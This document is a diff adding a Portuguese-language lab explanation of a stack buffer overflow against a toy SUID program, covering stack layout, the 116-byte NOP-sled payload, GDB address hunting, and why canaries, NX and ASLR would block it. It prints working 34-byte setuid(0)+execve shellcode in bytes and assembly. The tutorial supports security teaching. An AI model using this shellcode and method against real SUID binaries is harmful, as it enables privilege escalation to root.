@@ -1,0 +1,296 @@
+================================================================================
+  TEORIA: BUFFER OVERFLOW COM INJEÇÃO DE SHELLCODE
+  Baseado no exploit do programa vuln.c
+================================================================================
+
+
+1. O PROGRAMA VULNERÁVEL
+────────────────────────────────────────────────────────────────────────────────
+
+O código-fonte é este:
+
+    void func(char *name) {
+        char buf[100];
+        strcpy(buf, name);
+        printf("Welcome %s\n", buf);
+    }
+
+    int main(int argc, char *argv[]) {
+        func(argv[1]);
+        return 0;
+    }
+
+O problema está em duas linhas:
+
+  1. char buf[100]  — reserva exatamente 100 bytes na pilha
+  2. strcpy(buf, name) — copia o argumento para buf SEM verificar o tamanho
+
+strcpy copia bytes da origem para o destino até encontrar um '\0' (byte nulo).
+Se o argumento tiver mais de 100 bytes, a cópia continua para além de buf,
+sobrescrevendo outras regiões da memória. Isso é um buffer overflow.
+
+
+2. A PILHA (STACK) E COMO ELA FUNCIONA
+────────────────────────────────────────────────────────────────────────────────
+
+A pilha é uma região de memória que o programa usa para gerenciar chamadas de
+função. Ela cresce de endereços altos para endereços baixos.
+
+Quando func() é chamada, o processador organiza a pilha assim:
+
+    Endereço ALTO  ┌───────────────────────────┐
+                   │  argv[1] (argumento)       │  ← o dado que controlamos
+                   ├───────────────────────────┤
+                   │  endereço de retorno (RET) │  ← para onde func() volta
+                   ├───────────────────────────┤
+                   │  EBP salvo                 │  ← frame pointer anterior
+                   ├───────────────────────────┤
+                   │  padding de alinhamento   │  ← o GCC adiciona 8 bytes
+                   ├───────────────────────────┤
+                   │  buf[100]                  │  ← nosso buffer
+    Endereço BAIXO └───────────────────────────┘
+                              ↑
+                             ESP (topo da pilha)
+
+Disposição em bytes a partir do início de buf:
+  [0 ... 99]   → buf propriamente dito (100 bytes)
+  [100 ... 107] → padding de alinhamento (8 bytes, adicionado pelo GCC)
+  [108 ... 111] → EBP salvo (4 bytes)
+  [112 ... 115] → endereço de retorno (4 bytes)  ← ALVO DO ATAQUE
+
+Total: 116 bytes até o fim do endereço de retorno.
+
+Quando func() termina, o processador carrega o endereço de retorno da pilha
+para o registrador EIP e salta para lá. Se sobrescrevermos esse valor,
+controlamos para onde o programa vai depois de func() terminar.
+
+
+3. O QUE É O ENDEREÇO DE RETORNO E POR QUE ELE IMPORTA
+────────────────────────────────────────────────────────────────────────────────
+
+O registrador EIP (Instruction Pointer) sempre aponta para a próxima instrução
+a ser executada. Ao chamar uma função, o processador:
+
+  1. Salva o EIP atual na pilha (endereço de retorno)
+  2. Salta para o início da função chamada
+  3. Quando a função executa RET, carrega o endereço salvo de volta para EIP
+
+Se conseguirmos substituir esse endereço salvo na pilha por um endereço que
+aponta para o nosso shellcode, o processador vai executar o nosso código
+assim que func() retornar.
+
+
+4. CONSTRUÇÃO DO PAYLOAD (116 BYTES)
+────────────────────────────────────────────────────────────────────────────────
+
+O payload enviado como argv[1] tem a seguinte estrutura:
+
+  ┌──────────────────────────┬───────────────────┬─────────────────┐
+  │  NOP sled                │  Shellcode        │  Endereço alvo  │
+  │  78 x \x90               │  34 bytes         │  4 bytes        │
+  └──────────────────────────┴───────────────────┴─────────────────┘
+  ← buf começa aqui                                ← sobrescreve RET
+
+  Total: 78 + 34 + 4 = 116 bytes
+
+  Nota: não há bytes de filler separados. O NOP sled é dimensionado
+  exatamente para que NOPs + shellcode = 112 bytes (offset até o EIP).
+
+NOP SLED (\x90 repetido):
+  NOP significa "No Operation" — o processador avança para a próxima instrução
+  sem fazer nada. Colocar uma sequência de NOPs antes do shellcode cria uma
+  zona de aterrissagem: se o endereço de retorno apontar para qualquer byte
+  dentro do sled, o processador desliza pelos NOPs até chegar no shellcode.
+  Isso compensa a imprecisão na estimativa do endereço.
+  Com 78 bytes de sled, qualquer endereço dentro dessa faixa funciona.
+
+SHELLCODE (34 bytes):
+  Código de máquina que será executado. No nosso caso, chama setuid(0)
+  para garantir root e depois abre um shell (detalhado na seção 6).
+  São 34 bytes, não 31 — a diferença são os 3 bytes de sub esp,0x40
+  necessários para evitar o bug de auto-sobrescrita (ver seção 6).
+
+ENDEREÇO ALVO (4 bytes, little endian):
+  O valor que vai sobrescrever o endereço de retorno. Aponta para algum ponto
+  dentro do NOP sled — não precisamos acertar o byte exato do shellcode.
+
+  Em arquiteturas x86 (little endian), o endereço é escrito de trás para
+  frente. Por exemplo, 0xffffd490 vira: \x90\xd4\xff\xff.
+
+
+5. COMO ENCONTRAR O ENDEREÇO CORRETO
+────────────────────────────────────────────────────────────────────────────────
+
+Usamos o GDB para inspecionar a memória durante a execução:
+
+  gdb -q vuln
+  break func          ← pausa a execução ao entrar em func()
+  run $(python3 -c 'print("A"*116)')
+
+  print $ebp          ← endereço do frame pointer salvo
+  print $ebp - 0x6c   ← início de buf (ebp menos 108 = 100 buf + 8 padding)
+
+O endereço de buf nos dá a âncora. Somamos 20 bytes (0x14) para apontar para
+o meio do NOP sled:
+
+  alvo = endereço_de_buf + 0x14
+
+PROBLEMA: O GDB adiciona variáveis de ambiente próprias (LINES, COLUMNS, TERM)
+que ocupam espaço na pilha e deslocam todos os endereços para baixo. Fora do
+GDB, a pilha está em endereços maiores (mais altos) do que o visto no GDB —
+tipicamente 0x60 a 0x80 bytes acima.
+
+Por isso é necessário buscar o endereço certo por tentativa e erro, testando
+valores em incrementos de 8 bytes ao redor da estimativa inicial.
+
+RESTRIÇÃO: o endereço não pode conter bytes nulos (\x00), porque strcpy
+interrompe a cópia no primeiro \x00. Endereços como 0xffffce00 são inválidos
+para esse exploit.
+
+
+6. O SHELLCODE: SETUID + EXECVE (34 bytes)
+────────────────────────────────────────────────────────────────────────────────
+
+O shellcode chama duas funções do kernel via interrupção de sistema (int 0x80):
+
+  CHAMADA 1 — setuid(0):
+
+    xor eax, eax     ; eax = 0
+    xor ebx, ebx     ; ebx = 0 (argumento: uid alvo = 0 = root)
+    mov al, 23       ; número da syscall setuid = 23 (0x17)
+    int 0x80         ; executa: setuid(0)
+
+  Isso define o UID real do processo como 0 (root). Sem essa chamada, o bash
+  detecta que foi iniciado por um binário SUID e descarta o privilégio
+  elevado por segurança (comportamento padrão do bash desde a versão 4.4).
+  Com setuid(0), o privilégio é efetivado antes de o shell ser aberto.
+
+  FIX OBRIGATÓRIO — sub esp, 0x40 (bug de auto-sobrescrita):
+
+    sub esp, 0x40    ; move ESP 64 bytes abaixo do shellcode
+
+  Ao entrar no shellcode, ESP aponta logo acima do último byte do shellcode
+  na pilha. Os push's da chamada execve gravam nessa região — ou seja,
+  sobrescrevem os próprios bytes do shellcode antes de executá-los, causando
+  SIGSEGV. A instrução sub esp,0x40 afasta o ponteiro de pilha 64 bytes para
+  baixo, garantindo que os push's não atinjam a área do shellcode.
+  Sem essa instrução, o exploit trava mesmo com o overflow funcionando.
+
+  CHAMADA 2 — execve("/bin//sh", NULL, NULL):
+
+    xor eax, eax     ; zera eax novamente (após setuid eax pode ser não-zero)
+    push eax         ; empurra 0 (terminador de string)
+    push 0x68732f2f  ; empurra "//sh" (4 bytes, little endian)
+    push 0x6e69622f  ; empurra "/bin" (4 bytes, little endian)
+    mov ebx, esp     ; ebx = ponteiro para a string "/bin//sh"
+    xor ecx, ecx     ; ecx = NULL (argv)
+    xor edx, edx     ; edx = NULL (envp)
+    mov al, 11       ; número da syscall execve = 11 (0x0b)
+    int 0x80         ; executa: execve("/bin//sh", NULL, NULL)
+
+  "/bin//sh" em vez de "/bin/sh": a barra dupla é ignorada pelo kernel e serve
+  para a string ter exatamente 8 bytes (múltiplo de 4), facilitando o push.
+
+  Bytes completos do shellcode (34 bytes):
+  \x31\xc0\x31\xdb\xb0\x17\xcd\x80\x83\xec\x40\x31\xc0\x50
+  \x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9
+  \x31\xd2\xb0\x0b\xcd\x80
+
+  O shellcode evita bytes nulos (\x00) intencionalmente:
+  - Usa XOR para zerar registradores (em vez de MOV eax, 0 que gera \x00)
+  - Usa MOV AL (1 byte) em vez de MOV EAX (4 bytes) para os números de syscall
+  Isso é necessário porque strcpy para ao encontrar \x00.
+
+
+7. O BIT SUID E POR QUE ELE IMPORTA
+────────────────────────────────────────────────────────────────────────────────
+
+SUID (Set User ID) é uma permissão especial de arquivo no Linux. Quando um
+executável tem o bit SUID ativado e pertence ao root:
+
+  -r-sr-x--- 1 root wille vuln
+
+  ...qualquer usuário autorizado que execute esse binário o faz com os
+  privilégios do dono (root), não com os seus próprios.
+
+Configuração usada no experimento:
+  chown root:test vuln    ← dono = root, grupo = test
+  chmod 550 vuln          ← dono: r-x, grupo: r-x, outros: ---
+  chmod u+s vuln          ← ativa SUID: quando executado, roda como root
+
+Confirme com ls -la:
+  -r-sr-x--- 1 root test vuln
+
+Sem o SUID, o shellcode abre um shell com o UID do usuário normal (test)
+e o exploit não escala privilégios. Com o SUID e o setuid(0) no shellcode,
+o shell abre com UID 0 (root).
+
+
+8. PROTEÇÕES DESATIVADAS E POR QUÊ CADA UMA IMPEDIRIA O ATAQUE
+────────────────────────────────────────────────────────────────────────────────
+
+STACK CANARY (-fno-stack-protector desativa a proteção):
+  O GCC insere um valor aleatório ("canário") entre o buf e o endereço de
+  retorno. Antes de retornar, a função verifica se o canário foi alterado.
+  Um overflow que sobrescreva o endereço de retorno também destrói o canário,
+  e o programa aborta antes de executar o RET.
+  → Nosso exploit sobrescreveria o canário sem saber o valor correto,
+    causando abort antes de o shellcode executar.
+
+NX / DEP (-z execstack desativa a proteção):
+  NX (No-eXecute) marca as páginas de memória da pilha como não-executáveis.
+  O processador recusa executar código que esteja na pilha.
+  → Nosso shellcode está na pilha. Sem -z execstack, o CPU lançaria uma
+    exceção ao tentar executá-lo.
+
+ASLR (desativado via /proc/sys/kernel/randomize_va_space):
+  Address Space Layout Randomization aleatoriza os endereços base da pilha,
+  heap e bibliotecas a cada execução. O endereço de buf muda toda vez que
+  o programa roda.
+  → Sem saber onde buf está, não conseguimos calcular para onde apontar o
+    endereço de retorno. O NOP sled ajuda, mas não o suficiente quando a
+    aleatorização é de vários megabytes.
+
+Em sistemas modernos, as três proteções estão ativas simultaneamente.
+Contorná-las requer técnicas adicionais (ret2libc, ROP chains, leak de
+endereços, heap spraying, etc.) e está fora do escopo deste experimento.
+
+
+9. FLUXO COMPLETO DO ATAQUE
+────────────────────────────────────────────────────────────────────────────────
+
+  [usuário teste]
+       │
+       ▼
+  ./vuln <payload de 116 bytes>
+       │
+       ▼
+  main() chama func(argv[1])
+       │
+       ▼
+  Pilha montada:
+  [buf: NOPs + shellcode + filler | EBP salvo | ENDEREÇO DE RETORNO]
+       │
+  strcpy copia os 116 bytes para buf
+  Os últimos 4 bytes sobrescrevem o endereço de retorno com nosso alvo
+       │
+       ▼
+  func() executa RET
+  CPU carrega o endereço falso → salta para dentro do NOP sled
+       │
+       ▼
+  CPU desliza pelos NOPs até o shellcode
+       │
+       ▼
+  Shellcode executa setuid(0) → UID do processo vira 0 (root)
+       │
+       ▼
+  Shellcode executa execve("/bin//sh") → abre shell
+       │
+       ▼
+  Shell aberto com UID 0
+  $ whoami
+  root
+
+
+================================================================================
